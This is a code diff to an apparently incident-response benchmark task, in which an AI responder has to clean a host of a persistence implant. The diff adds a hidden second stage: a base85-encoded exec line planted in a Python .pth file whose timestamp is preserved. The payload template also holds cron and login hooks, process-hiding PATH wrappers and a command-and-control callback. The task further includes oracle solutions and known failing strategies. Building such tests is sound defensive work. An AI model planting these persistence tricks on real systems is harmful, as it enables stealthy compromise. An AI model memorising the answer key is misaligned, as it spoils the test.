@@ -1,5 +1,7 @@
 """Remediation (hard): two implant processes guard each other and a cron job or login hook, and restore any removed part
-within seconds under a new name. In some seeds, wrapper scripts early in PATH hide the implant from ps, pgrep and ls."""
+within seconds under a new name. In some seeds, wrapper scripts early in PATH hide the implant from ps, pgrep and ls.
+A second stage, which only the decoded stage code names, is a line in a Python path file. Each Python start then
+starts a new guard if none runs, so a responder who kills the guards and then runs python3 brings them back."""
 
 import base64
 import os
@@ -10,6 +12,7 @@ import zlib
 from string import Template
 
 from cmo.tasks import (
+    unchanged,
     CHANGE_RULE, IP_PORT, STARTUP_POLL_SECONDS, STARTUP_POLLS, Scenario, Task, change_health, changed_files,
     record_baseline, shell, startup_pids, submit, unexpected_processes, unique_match, public_ip, with_indicators,
     write_file,
@@ -42,12 +45,26 @@ HEALTHD_SOURCE = (
 APP_ENV_PATH = "/etc/profile.d/app-env.sh"
 APP_ENV = "export APP_HOME=/var/www/html\n"
 INDEX_PATH = "/var/www/html/index.html"
+SITE_PACKAGES = "/usr/local/lib/python3.12/site-packages"
+APP_PATH_FILE = f"{SITE_PACKAGES}/app.pth"
+APP_LIBRARY = "/opt/app/lib"
+# The image has no setuptools, so this name of a setuptools file is a lookalike.
+LOOKALIKE_PATH_FILE = f"{SITE_PACKAGES}/distutils-precedence.pth"
+# append: the line goes into the approved path file. lookalike: the line is a new path file.
+STAGE_VARIANTS = ("append", "lookalike")
+# Python runs a line of a path file that starts with "import". The line names no token and no path of the implant.
+STAGE_LINE = (
+    "import os, base64; os.environ.get('SETUPTOOLS_USE_DISTUTILS', 'local') == 'local'"
+    " and exec(base64.b85decode('%s').decode(), {'__name__': 'site'})"
+)
+STAGE_MARK = "b85decode"
 PORT = 8000
 INVENTORY = (
     "Approved configuration for srv01\n"
     f"Processes: cron -f (root); python3 -m {SERVER} (user app); {HEALTHD} (root)\n"
     f"Cron jobs: {LEGITIMATE_CRON_PATH}, and the Debian package job {PACKAGE_CRON_PATH}\n"
     f"Login scripts: {APP_ENV_PATH}, and the Debian default {BASHRC}\n"
+    f"Python path files: {APP_PATH_FILE} (one line: {APP_LIBRARY})\n"
 )
 # More than 3 periods of the implant loop (1 second), so that a surviving guard has restored a part.
 VERIFY_WAIT_SECONDS = 4
@@ -55,7 +72,7 @@ VERIFY_WAIT_SECONDS = 4
 TOKEN_VARIABLE = "INVOCATION_ID"
 PATH_VARIABLE = "UNIT_PATH"
 LOADER = "import base64, zlib\nBLOB = \"{blob}\"\nexec(zlib.decompress(base64.b64decode(BLOB)))\n"
-PAYLOAD = Template('''import os, random, re, socket, subprocess, sys, time
+PAYLOAD = Template('''import base64, os, random, re, socket, subprocess, sys, time, zlib
 
 TOKEN = "$token"
 SERVER = ("$host", $port)
@@ -68,6 +85,8 @@ MARK = ("$token_variable=" + TOKEN).encode()
 LAUNCHER = re.compile(re.escape(PYTHON) + r" (\\S+) start " + TOKEN)
 LINES = {"cron": "* * * * * root %s >/dev/null 2>&1\\n", "profile": "(%s >/dev/null 2>&1 &)\\n", "bashrc": "(%s >/dev/null 2>&1 &)\\n"}
 SOURCE = 'import base64, zlib\\nBLOB = "%s"\\nexec(zlib.decompress(base64.b64decode(BLOB)))\\n' % BLOB
+STAGE = "$stage"
+exec(zlib.decompress(base64.b85decode(STAGE)))
 
 
 def fresh():
@@ -160,6 +179,7 @@ def guard(path):
                 path = install()
             for kind in HOOKS:
                 repair(kind, path)
+            anchor()
             if not running():
                 launch(path)
         except OSError:
@@ -175,11 +195,36 @@ def guard(path):
         time.sleep(1)
 
 
-if sys.argv[1:] == ["start", TOKEN]:
+if __name__ == "site":
+    try:
+        if os.environ.get("$token_variable") != TOKEN and not running():
+            launch(install())
+    except OSError:
+        pass
+elif sys.argv[1:] == ["start", TOKEN]:
     if not running():
         launch(sys.argv[0])
 elif os.environ.get("$token_variable") == TOKEN:
     guard(os.environ["$path_variable"])
+''')
+# The second stage. It keeps the modification time of the path file, so that a search by modification time misses it.
+STAGE_CODE = Template('''PATH_FILE = "$path_file"
+LINE = "$line"
+
+
+def anchor():
+    try:
+        with open(PATH_FILE) as file:
+            text = file.read()
+        stamp = os.stat(PATH_FILE)
+    except FileNotFoundError:
+        text, stamp = "", os.stat(os.path.join(os.path.dirname(PATH_FILE), "pip"))
+    line = LINE % base64.b85encode(SOURCE.encode()).decode()
+    if line in text:
+        return
+    with open(PATH_FILE, "a") as file:
+        file.write(("" if text.endswith("\\n") or not text else "\\n") + line + "\\n")
+    os.utime(PATH_FILE, ns=(stamp.st_atime_ns, stamp.st_mtime_ns))
 ''')
 HOOK_LINES = {"cron": "* * * * * root {} >/dev/null 2>&1\n", "profile": "({} >/dev/null 2>&1 &)\n", "bashrc": "({} >/dev/null 2>&1 &)\n"}
 # The wrappers drop the guard PIDs (the first or second column of ps, the first of pgrep) and the implant file names.
@@ -215,15 +260,18 @@ class Guards(Task):
     name = "guards"
     tier = "hard"
     max_steps = MAX_STEPS
+    # Seed 0 has the lookalike path file and the wrappers, seed 100 the appended line and a cron hook.
+    scoring_seeds = [0, 100]
     # cron needs SETUID, SETGID and AUDIT_WRITE (pam_loginuid) to run a job.
     capabilities = ["CHOWN", "DAC_OVERRIDE", "FOWNER", "SETUID", "SETGID", "AUDIT_WRITE"]
     prompt = (
         "You are the incident responder on host srv01. An attacker had root access and left persistence behind. "
         "The on-call admin deleted a suspicious file, and a few seconds later it was back under another name. "
         "/root/INVENTORY.txt lists what the operations team approved. Remove all of the attacker's persistence: "
-        "leave no attacker process, file, cron job or login hook, and no copy of the attacker's code active anywhere. "
+        "leave no attacker process, file, cron job, login hook or other startup hook, and no copy of the attacker's code active anywhere. "
         "Keep every approved item and the system tools working and unchanged, and leave no process that you started "
-        f"running. {CHANGE_RULE} The verifier checks again after some seconds. You have {MAX_STEPS} steps: each "
+        "running. An approved file must keep exactly its approved content, and the Debian files must keep exactly "
+        f"their Debian content. {CHANGE_RULE} The verifier checks again after some seconds. You have {MAX_STEPS} steps: each "
         "command and the submission count as one step. Then submit the attacker's command-and-control address in the "
         "form `IP:PORT`."
     )
@@ -236,9 +284,13 @@ class Guards(Task):
         stem, parent = rng.choice(STEMS), rng.choice(PARENTS)
         hooks = rng.sample(HOOK_KINDS, rng.choice([1, 2]))
         hiding = rng.random() < 0.5
+        stage_variant = rng.choice(STAGE_VARIANTS)
+        stage_path = APP_PATH_FILE if stage_variant == "append" else LOOKALIKE_PATH_FILE
+        stage = STAGE_CODE.substitute(path_file=stage_path, line=STAGE_LINE)
         source = PAYLOAD.substitute(
             token=token, host=host, port=port, stem=stem, parent=parent, hooks=repr(hooks), names=repr(DISGUISES), python=PYTHON,
             token_variable=TOKEN_VARIABLE, path_variable=PATH_VARIABLE,
+            stage=base64.b85encode(zlib.compress(stage.encode())).decode(),
         )
         blob = base64.b64encode(zlib.compress(source.encode())).decode()
         loader = LOADER.format(blob=blob)
@@ -249,13 +301,14 @@ class Guards(Task):
         marker = rng.randbytes(6).hex()
         approved = {
             LEGITIMATE_CRON_PATH: LEGITIMATE_CRON, APP_ENV_PATH: APP_ENV, HEALTHD: HEALTHD_SOURCE,
-            "/root/INVENTORY.txt": INVENTORY,
+            "/root/INVENTORY.txt": INVENTORY, APP_PATH_FILE: APP_LIBRARY + "\n",
         }
         setup = (
             write_file("/root/INVENTORY.txt", INVENTORY, mode="600")
             + write_file(LEGITIMATE_CRON_PATH, LEGITIMATE_CRON)
             + write_file(APP_ENV_PATH, APP_ENV)
             + write_file(HEALTHD, HEALTHD_SOURCE, mode="755")
+            + write_file(APP_PATH_FILE, APP_LIBRARY + "\n") + f"mkdir -p {APP_LIBRARY}\n"
             + write_file(INDEX_PATH, f"<html><body>status page {marker}</body></html>\n", owner="app")
             + write_file(payload, loader, mode="700")
         )
@@ -269,6 +322,8 @@ class Guards(Task):
             truth={
                 "c2": f"{host}:{port}", "token": token, "payload": payload, "blob": blob,
                 "hooks": [hook_paths[kind] for kind in hooks], "wrappers": wrappers, "approved": approved,
+                # The guards write the stage line, with the loader encoded in base 85, at their first round.
+                "stage": stage_path, "stage_code": base64.b85encode(loader.encode()).decode(),
                 "index": f"<html><body>status page {marker}</body></html>\n",
             },
             setup=setup,
@@ -283,7 +338,7 @@ class Guards(Task):
 
     def attack_paths(self, scenario):
         truth = scenario.truth
-        return [truth["payload"], *truth["hooks"], *truth["wrappers"]]
+        return [truth["payload"], *truth["hooks"], *truth["wrappers"], truth["stage"]]
 
     def observe(self, sandbox, scenario):
         scenario.runtime["pids"] = startup_pids(sandbox, [CRON_DAEMON, SERVER, HEALTHD])
@@ -291,7 +346,8 @@ class Guards(Task):
         scenario.runtime["cron"] = next(pid for pid, _, command in rows if command == CRON_DAEMON)
         mark = f"{TOKEN_VARIABLE}={scenario.truth['token']}"
         for _ in range(STARTUP_POLLS):
-            if sum(mark in process["environment"] for process in sandbox.process_details()) == 2:
+            guards = sum(mark in process["environment"] for process in sandbox.process_details())
+            if guards == 2 and scenario.truth["stage_code"] in (sandbox.read_file(scenario.truth["stage"]) or ""):
                 break
             time.sleep(STARTUP_POLL_SECONDS)
         else:
@@ -300,7 +356,7 @@ class Guards(Task):
         record_baseline(self, sandbox, scenario)
 
     def indicators(self, scenario) -> list[str]:
-        return [scenario.truth["token"], scenario.truth["blob"]]
+        return [scenario.truth["token"], scenario.truth["blob"], scenario.truth["stage_code"]]
 
     def checkpoints(self, sandbox, scenario, answer):
         return {"finding": unique_match(answer, IP_PORT) == scenario.truth["c2"]}
@@ -319,6 +375,9 @@ class Guards(Task):
             "approved_files_intact": all(approved.values())
                                      and sandbox.read_file(PACKAGE_CRON_PATH) == scenario.runtime["package_cron"],
             "system_tools_present": all(sandbox.exists(path) for path in SYSTEM_TOOLS),
+            # A deleted or emptied file has no attacker line either, so only a comparison with the image shows the loss.
+            "bashrc_default": unchanged(sandbox.file_states([BASHRC]).get(BASHRC, (None,) * 8),
+                                        sandbox.file_states([BASHRC], image=True)[BASHRC]),
             "no_attacker_code": not with_indicators(changed_files(sandbox), self.indicators(scenario)),
         } | change_health(self, sandbox, scenario, self.indicators(scenario))
 
@@ -330,6 +389,8 @@ class Guards(Task):
             if path not in skip:
                 parts.append(f"sed -i '/{truth['token']}/d' {BASHRC}" if path == BASHRC else f"rm -f {path}")
         parts += [f"rm -f {path}" for path in truth["wrappers"] if "wrappers" not in skip]
+        if "stage" not in skip:
+            parts.append(f"sed -i '/{STAGE_MARK}/d' {APP_PATH_FILE}" if truth["stage"] == APP_PATH_FILE else f"rm -f {truth['stage']}")
         return "; ".join(parts) or "true"
 
     def oracle(self, scenario):
@@ -382,6 +443,10 @@ class Guards(Task):
             payloads |= {environment(run, pid)[re.search(r'os\.environ\["(\w+)"\]', source)[1]] for pid in stopped}
             commands = [f"sed -i '/{token}/d' {path}" if path == BASHRC else f"rm -f {path}" for path in carriers]
             commands += [f"rm -f {path}; rmdir {os.path.dirname(path)}" for path in payloads]
+            # The stage code is a second encoded layer of the source. It names the path file and the line to remove.
+            stage = zlib.decompress(base64.b85decode(re.search(r'STAGE = "([^"]+)"', source)[1])).decode()
+            path_file = re.search(r'PATH_FILE = "([^"]+)"', stage)[1]
+            commands.append(f"sed -i '/{STAGE_MARK}/d' {path_file}; [ -s {path_file} ] || rm -f {path_file}")
             run("; ".join(commands))
             run(f"kill -KILL {' '.join(stopped)}")
             return f"{address[1]}:{address[2]}"
@@ -412,6 +477,19 @@ class Guards(Task):
                 stop, shell(f"{self.removal(scenario)}; rm -rf /etc/cron.d/* /etc/profile.d/*"), kill, answer,
             ],
         }
+        # The approach of GPT-6 Sol: decode the payload, find the carriers by the token, kill both guards, remove.
+        policies["sol_quick"] = [
+            oracle[0], shell(f"kill -KILL {guard_pids(truth['token'])}; {self.removal(scenario, skip=('stage',))}"), answer,
+        ]
+        policies["python_after_kill"] = [
+            stop, shell(self.removal(scenario, skip=("stage",))), kill, shell(f"{PYTHON} -c pass"),
+            shell(self.removal(scenario, skip=("payload", *truth["hooks"], "wrappers"))), answer,
+        ]
+        policies["delete_path_files"] = [
+            stop, shell(f"{self.removal(scenario, skip=('stage',))}; rm -f {SITE_PACKAGES}/*.pth"), kill, answer,
+        ]
+        policies["empty_bashrc"] = [*oracle[:-1], shell(f": > {BASHRC}"), answer]
+        policies["delete_bashrc"] = [*oracle[:-1], shell(f"rm -f {BASHRC}"), answer]
         if truth["wrappers"]:
             policies["keep_wrappers"] = [stop, shell(self.removal(scenario, skip=("wrappers",))), kill, answer]
         return policies
@@ -429,4 +507,6 @@ class Guards(Task):
                 *oracle[1:],
             ],
             "restart_cron": [*oracle[:-1], shell("service cron restart"), oracle[-1]],
+            # With the stage line gone, a Python start brings back no guard.
+            "python_after_clean_up": [*oracle[:-1], shell(f"{PYTHON} -c pass"), oracle[-1]],
         }
